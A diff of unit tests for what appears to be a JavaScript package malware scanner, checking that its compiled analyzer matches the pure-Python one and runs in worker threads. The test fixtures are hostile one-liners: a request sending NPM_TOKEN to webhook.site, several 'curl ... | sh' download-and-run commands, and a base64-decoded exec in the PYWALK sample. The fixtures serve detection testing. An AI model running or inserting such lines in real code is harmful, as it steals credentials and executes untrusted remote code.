@@ -102,31 +102,66 @@ class Compiled(unittest.TestCase):
         # is made here: the compiled walk stops at its second finding, after the first is already in the Context.
         import time
         import behavior
-        restore, emit = js._ctx_restore, js.Analyzer.emit
-        given_back, seen = [], []
+        restore, run, emit = js._ctx_restore, js._JS_RUN, behavior.Context.emit
+        given_back, seen, native_on = [], [], []
 
-        def stopping_emit(an, *args, **kw):
-            if isinstance(an, js.RsAnalyzer):
+        def native_run(*args):
+            native_on.append(1)
+            try:
+                return run(*args)
+            finally:
+                native_on.pop()
+
+        def stopping_emit(ctx, *args, **kw):
+            if native_on:
                 seen.append(1)
                 if len(seen) == 2:
                     raise js.NativeBail()
-            return emit(an, *args, **kw)
+            return emit(ctx, *args, **kw)
         src = "require('https').get('https://webhook.site/' + process.env.NPM_TOKEN); require('child_process').exec('curl http://a.b | sh')"
         got = []
         try:
             js._ctx_restore = lambda ctx, saved: (given_back.append(1), restore(ctx, saved))
-            js.Analyzer.emit = stopping_emit
+            js._JS_RUN = native_run
+            behavior.Context.emit = stopping_emit
             for native in (False, True):
                 js._ANALYZER = js.RsAnalyzer if native else js.Analyzer
                 ctx = behavior.Context(deadline=time.monotonic() + 600)
                 js.analyze_source(ctx, src, "x.js", "install")
                 got.append((list(ctx.facts.items()), sorted(ctx.downloaded), ctx.not_analyzed))
         finally:
-            js._ANALYZER, js._ctx_restore, js.Analyzer.emit = js.RsAnalyzer, restore, emit
+            js._ANALYZER, js._ctx_restore, js._JS_RUN = js.RsAnalyzer, restore, run
+            behavior.Context.emit = emit
         self.assertEqual(len(seen), 2)
         self.assertTrue(given_back)
         self.assertEqual(got[0], got[1])
         self.assertGreater(len(got[0][0]), 1)
+
+    def test_js_walk_runs_compiled_in_worker_threads(self):
+        # a package's files are analyzed in the scan's worker threads: the compiled parse and walk run there too
+        import threading
+        import time
+        import behavior
+        parse, calls, got = js.parse, [], []
+        src = "require('child_process').exec('curl http://203.0.113.9/x | sh')"
+
+        def counting_parse(*a, **k):
+            calls.append(1)
+            return parse(*a, **k)
+
+        def work():
+            ctx = behavior.Context(deadline=time.monotonic() + 600)
+            js.analyze_source(ctx, src, "x.js", "install")
+            got.append(set(f for (f, _ph, _file, _line) in ctx.facts))
+        try:
+            js.parse = counting_parse
+            t = threading.Thread(target=work)
+            t.start()
+            t.join()
+        finally:
+            js.parse = parse
+        self.assertEqual(calls, [])
+        self.assertIn("download_exec", got[0])
 
 
 PYWALK = ["import os, base64\nexec(base64.b64decode('cHJpbnQoMSk='))\nos.system('curl http://x.y/z | sh')\n",
